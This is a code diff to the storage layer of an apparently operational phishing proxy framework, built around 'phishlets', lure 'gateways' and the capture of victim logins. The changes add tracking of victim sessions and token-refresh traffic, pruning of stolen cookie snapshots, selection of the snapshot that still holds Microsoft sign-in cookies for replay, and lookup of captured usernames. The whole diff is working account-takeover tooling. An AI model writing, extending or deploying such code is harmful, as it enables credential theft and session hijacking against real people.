@@ -1,4 +1,4 @@
-'use strict';
+﻿'use strict';
 
 // SQLite store: WAL journal, append-only captures, derived session index.
 //
@@ -107,6 +107,9 @@ CREATE TABLE IF NOT EXISTS gateways (
   dest_url      TEXT,
   ttl_ms        INTEGER NOT NULL DEFAULT 0,
   active        INTEGER NOT NULL DEFAULT 1,
+  -- JSON object of operator-edited words for the page's {{key|default}} slots.
+  -- Nullable: an untouched gateway renders from the defaults in its own html.
+  vars          TEXT,
   created_at    INTEGER NOT NULL,
   hits          INTEGER NOT NULL DEFAULT 0
 );
@@ -128,7 +131,13 @@ const SESSION_COLUMNS = [
   ['score', 'TEXT'],
   ['expires_at', 'INTEGER'],
   ['upn', 'TEXT'],
-  ['state', 'TEXT']
+  ['state', 'TEXT'],
+  // The row this session continues (silent auth / token refresh in the same
+  // browser). NULL = a capture root, i.e. a victim login that stands on its own.
+  ['parent_id', 'TEXT'],
+  // Last touch by the VICTIM. `last_seen` also moves on server-side keepalive
+  // walks, so the dashboard's "seen" must not read it (everything looked "just now").
+  ['last_activity', 'INTEGER']
 ];
 
 // The one index phase 10 hangs off. Captures become "one row per (session,
@@ -151,14 +160,19 @@ class SqliteStore {
     // first fails with "no column named method".
     this.migrate();
     this.prepare();
+    // Latest-snapshot jar length per session, keyed on the snapshot head so a
+    // new snapshot invalidates it. Snapshot rows are ~14 KB and `listSessions`
+    // runs on every dashboard poll; without this the list parsed 500 jars per
+    // poll and starved the proxy on a 1-vCPU box.
+    this.cookieMemo = new Map();
   }
 
   prepare() {
     const db = this.db;
     this.stmt = {
       upsertSession: db.prepare(`
-        INSERT INTO sessions (id, phishlet, host, first_seen, last_seen, ip, user_agent, referer, method, provider, upn, state, expires_at, score)
-        VALUES (@id, @phishlet, @host, @at, @at, @ip, @ua, @referer, @method, @provider, @upn, @state, @expires_at, @score)
+        INSERT INTO sessions (id, phishlet, host, first_seen, last_seen, ip, user_agent, referer, method, provider, upn, state, expires_at, score, parent_id, last_activity)
+        VALUES (@id, @phishlet, @host, @at, @at, @ip, @ua, @referer, @method, @provider, @upn, @state, @expires_at, @score, @parent_id, @last_activity)
         ON CONFLICT (id) DO UPDATE SET
           last_seen = excluded.last_seen,
           ip = COALESCE(excluded.ip, sessions.ip),
@@ -167,7 +181,16 @@ class SqliteStore {
           upn = COALESCE(excluded.upn, sessions.upn),
           state = COALESCE(excluded.state, sessions.state),
           expires_at = COALESCE(excluded.expires_at, sessions.expires_at),
-          score = COALESCE(excluded.score, sessions.score)
+          score = COALESCE(excluded.score, sessions.score),
+          parent_id = COALESCE(sessions.parent_id, excluded.parent_id),
+          last_activity = COALESCE(excluded.last_activity, sessions.last_activity)
+      `),
+      setParent: db.prepare('UPDATE sessions SET parent_id = @parent WHERE id = @id'),
+      touch: db.prepare('UPDATE sessions SET last_activity = @at WHERE id = @id'),
+      sessionForClient: db.prepare(`
+        SELECT id FROM sessions
+        WHERE ip = @ip AND user_agent = @ua AND phishlet = @phishlet AND last_seen >= @since
+        ORDER BY last_seen DESC LIMIT 1
       `),
       linkIdentity: db.prepare('UPDATE sessions SET identity_id = @identity_id, upn = COALESCE(@upn, upn) WHERE id = @id'),
       setScore: db.prepare('UPDATE sessions SET score = @score, last_seen = @at WHERE id = @id'),
@@ -224,7 +247,15 @@ class SqliteStore {
       getSession: db.prepare('SELECT * FROM sessions WHERE id = ?'),
       listCaptures: db.prepare('SELECT * FROM captures WHERE session_id = ? ORDER BY at ASC'),
       listSnapshots: db.prepare('SELECT * FROM snapshots WHERE session_id = ? ORDER BY at DESC'),
-      latestSnapshot: db.prepare('SELECT * FROM snapshots WHERE session_id = ? ORDER BY at DESC LIMIT 1'),
+      latestSnapshot: db.prepare('SELECT cookies_json FROM snapshots WHERE session_id = ? ORDER BY at DESC LIMIT 1'),
+      // Index-only head of a session's snapshot stack; changes when one lands.
+      snapshotHead: db.prepare('SELECT COUNT(*) AS n, MAX(at) AS at FROM snapshots WHERE session_id = ?'),
+      pruneSnapshots: db.prepare(`
+        DELETE FROM snapshots WHERE at < @cutoff AND id NOT IN (
+          SELECT id FROM snapshots s WHERE s.at = (SELECT MAX(at) FROM snapshots x WHERE x.session_id = s.session_id)
+        )
+      `),
+  usernameFor: db.prepare("SELECT value FROM captures WHERE session_id = ? AND kind = 'credential' AND name IN ('username','email') ORDER BY at DESC LIMIT 1"),
       listLog: db.prepare('SELECT * FROM request_log ORDER BY at DESC LIMIT ?'),
       countSessions: db.prepare('SELECT COUNT(*) AS n FROM sessions'),
       credentialsFor: db.prepare(`
@@ -239,12 +270,13 @@ class SqliteStore {
     };
   }
 
-  ensureSession({ sessionId, phishlet, host, at, ip, ua, referer, method, provider, upn, state, expiresAt, score }) {
+  ensureSession({ sessionId, phishlet, host, at, ip, ua, referer, method, provider, upn, state, expiresAt, score, parentId, activity }) {
+    const when = at || Date.now();
     this.stmt.upsertSession.run({
       id: sessionId,
       phishlet: phishlet || 'unknown',
       host: host || '',
-      at: at || Date.now(),
+      at: when,
       ip: ip || null,
       ua: ua || null,
       referer: referer || null,
@@ -253,8 +285,26 @@ class SqliteStore {
       upn: upn || null,
       state: state || null,
       expires_at: expiresAt || null,
-      score: score || null
+      score: score || null,
+      parent_id: parentId || null,
+      last_activity: activity ? when : null
     });
+  }
+
+  touch(sessionId, at) {
+    this.stmt.touch.run({ id: sessionId, at: at || Date.now() });
+  }
+
+  // Latest session for a client, used to adopt silent-auth traffic after a
+  // restart (the in-memory reuse map is empty then).
+  sessionForClient(ip, ua, phishlet, since) {
+    return this.stmt.sessionForClient.get({ ip: ip || '', ua: ua || '', phishlet: phishlet || '', since: since || 0 }) || null;
+  }
+
+  // Detach a session from its parent (a session that turned out to hold its own
+  // login is a capture of its own, not a continuation).
+  setParent(sessionId, parentId) {
+    this.stmt.setParent.run({ id: sessionId, parent: parentId || null });
   }
 
   // Identity is the only layer proxy and device-code sessions merge at, and
@@ -369,10 +419,28 @@ class SqliteStore {
 
   // The card's "cookies" number must reflect the jar we actually hold, not the
   // subset of names a phishlet happened to declare. Derived from the latest
-  // snapshot so existing rows read correctly too.
+  // snapshot so existing rows read correctly too. Memoised on the snapshot head:
+  // the row itself is ~14 KB and only changes when a capture lands.
   snapshotCookieCount(sessionId) {
+    const head = this.stmt.snapshotHead.get(sessionId) || { n: 0, at: 0 };
+    if (!head.n) return 0;
+    const memo = this.cookieMemo.get(sessionId);
+    if (memo && memo.n === head.n && memo.at === head.at) return memo.count;
     const snap = this.stmt.latestSnapshot.get(sessionId);
-    return snap ? JSON.parse(snap.cookies_json).length : 0;
+    const count = snap ? JSON.parse(snap.cookies_json).length : 0;
+    if (this.cookieMemo.size > 5000) this.cookieMemo.clear();
+    this.cookieMemo.set(sessionId, { n: head.n, at: head.at, count });
+    return count;
+  }
+
+  // Drop old cookie snapshots so the store does not grow by ~1 MB per session
+  // per day. The newest snapshot of every session always survives (replay and
+  // readiness need it); `days` keeps a window of history for the drawer.
+  pruneSnapshots(days = 3) {
+    const cutoff = Date.now() - Math.max(1, days) * 86400e3;
+    const res = this.stmt.pruneSnapshots.run({ cutoff });
+    try { this.db.pragma('wal_checkpoint(TRUNCATE)'); } catch (err) { /* best effort */ }
+    return res.changes;
   }
 
   getSession(id) {
@@ -388,10 +456,28 @@ class SqliteStore {
     };
   }
 
+  usernameFor(sessionId) {
+    try {
+      const row = this.stmt.usernameFor.get(sessionId);
+      return row ? row.value : '';
+    } catch (err) { return ''; }
+  }
+
   latestCookies(sessionId) {
-    const snap = this.stmt.latestSnapshot.get(sessionId);
-    if (!snap) return null;
-    return { at: snap.at, reason: snap.reason, cookies: JSON.parse(snap.cookies_json) };
+    // A replay boot re-captures cookies and AAD writes neutered values
+    // (`MSPAuth=Disabled`) over the real ones, so "newest" is not always the
+    // useful snapshot. Prefer the newest snapshot in a small window that still
+    // carries a sign-in cookie; fall back to newest.
+    const snaps = this.stmt.listSnapshots.all(sessionId);
+    if (!snaps.length) return null;
+    const auth = /^(ESTSAUTH|ESTSAUTHPERSISTENT|ESTSAUTHLIGHT|__Host-MSAAUTHP|MSPAuth)$/i;
+    let pick = snaps[0];
+    for (const s of snaps) {
+      try {
+        if (JSON.parse(s.cookies_json).some((c) => c && auth.test(c.name))) { pick = s; break; }
+      } catch (err) { /* keep looking */ }
+    }
+    return { at: pick.at, reason: pick.reason, cookies: JSON.parse(pick.cookies_json) };
   }
 
   markCaptured(sessionId, at) {
@@ -458,6 +544,8 @@ class SqliteStore {
     }
     // Gateways gained an opt-in "session expired" beat after the first release.
     if (!hasColumn('gateways', 'reauth')) db.exec('ALTER TABLE gateways ADD COLUMN reauth INTEGER NOT NULL DEFAULT 0');
+    // ...and operator-editable page words ({{key|default}} slots).
+    if (!hasColumn('gateways', 'vars')) db.exec('ALTER TABLE gateways ADD COLUMN vars TEXT');
 
     db.exec(`
       CREATE TABLE IF NOT EXISTS identities (
@@ -550,11 +638,12 @@ class SqliteStore {
       ttl_ms: g.ttlMs || 0,
       active: g.active === false ? 0 : 1,
       reauth: g.reauth === false ? 0 : 1,
+      vars: g.vars || null,
       created_at: g.createdAt || Date.now(),
       hits: 0
     };
-    this.db.prepare(`INSERT INTO gateways (id,name,host,html,dest_mode,dest_url,ttl_ms,active,reauth,created_at,hits)
-      VALUES (@id,@name,@host,@html,@dest_mode,@dest_url,@ttl_ms,@active,@reauth,@created_at,@hits)`).run(row);
+    this.db.prepare(`INSERT INTO gateways (id,name,host,html,dest_mode,dest_url,ttl_ms,active,reauth,vars,created_at,hits)
+      VALUES (@id,@name,@host,@html,@dest_mode,@dest_url,@ttl_ms,@active,@reauth,@vars,@created_at,@hits)`).run(row);
     return this.getGateway(row.id);
   }
 
@@ -563,7 +652,7 @@ class SqliteStore {
     if (!cur) return null;
     const next = { ...cur, ...patch };
     this.db.prepare(`UPDATE gateways SET name=@name, host=@host, html=@html, dest_mode=@dest_mode,
-      dest_url=@dest_url, ttl_ms=@ttl_ms, active=@active, reauth=@reauth WHERE id=@id`).run({
+      dest_url=@dest_url, ttl_ms=@ttl_ms, active=@active, reauth=@reauth, vars=@vars WHERE id=@id`).run({
       id,
       name: next.name,
       host: String(next.host).toLowerCase(),
@@ -572,7 +661,8 @@ class SqliteStore {
       dest_url: next.dest_url,
       ttl_ms: Number(next.ttl_ms) || 0,
       active: next.active ? 1 : 0,
-      reauth: next.reauth ? 1 : 0
+      reauth: next.reauth ? 1 : 0,
+      vars: next.vars == null ? null : String(next.vars)
     });
     return this.getGateway(id);
   }
@@ -667,7 +757,7 @@ class MemoryStore {  constructor(file) {
     }
   }
 
-  ensureSession({ sessionId, phishlet, host, at, ip, ua, referer, method, provider, upn, state, expiresAt, score }) {
+  ensureSession({ sessionId, phishlet, host, at, ip, ua, referer, method, provider, upn, state, expiresAt, score, parentId, activity }) {
     const now = at || Date.now();
     const prev = this.sessions.get(sessionId);
     const row = prev
@@ -680,7 +770,9 @@ class MemoryStore {  constructor(file) {
         upn: upn || prev.upn,
         state: state || prev.state,
         expires_at: expiresAt || prev.expires_at,
-        score: score || prev.score
+        score: score || prev.score,
+        parent_id: prev.parent_id || parentId || null,
+        last_activity: activity ? now : (prev.last_activity || null)
       }
       : {
         id: sessionId, phishlet: phishlet || 'unknown', host: host || '',
@@ -688,10 +780,36 @@ class MemoryStore {  constructor(file) {
         referer: referer || null, creds_count: 0, cookie_count: 0, status: 'open',
         method: method || 'proxy', provider: provider || phishlet || 'proxy',
         upn: upn || null, state: state || null, expires_at: expiresAt || null,
-        score: score || null, identity_id: null
+        score: score || null, identity_id: null, parent_id: parentId || null,
+        last_activity: activity ? now : null
       };
     this.sessions.set(sessionId, row);
     this.append({ type: 'session', data: row });
+  }
+
+  setParent(sessionId, parentId) {
+    const row = this.sessions.get(sessionId);
+    if (!row) return;
+    row.parent_id = parentId || null;
+    this.append({ type: 'session', data: row });
+  }
+
+  touch(sessionId, at) {
+    const row = this.sessions.get(sessionId);
+    if (!row) return;
+    row.last_activity = at || Date.now();
+  }
+
+  sessionForClient(ip, ua, phishlet, since) {
+    let best = null;
+    for (const s of this.sessions.values()) {
+      if ((s.ip || '') !== (ip || '')) continue;
+      if ((s.user_agent || '') !== (ua || '')) continue;
+      if ((s.phishlet || '') !== (phishlet || '')) continue;
+      if ((s.last_seen || 0) < (since || 0)) continue;
+      if (!best || (s.last_seen || 0) > (best.last_seen || 0)) best = s;
+    }
+    return best ? { id: best.id } : null;
   }
 
   upsertIdentity({ upn, provider, displayName, at, notes }) {
@@ -916,3 +1034,5 @@ function openDb(file) {
 }
 
 module.exports = { openDb, SqliteStore, MemoryStore, SCHEMA, uuid };
+
+
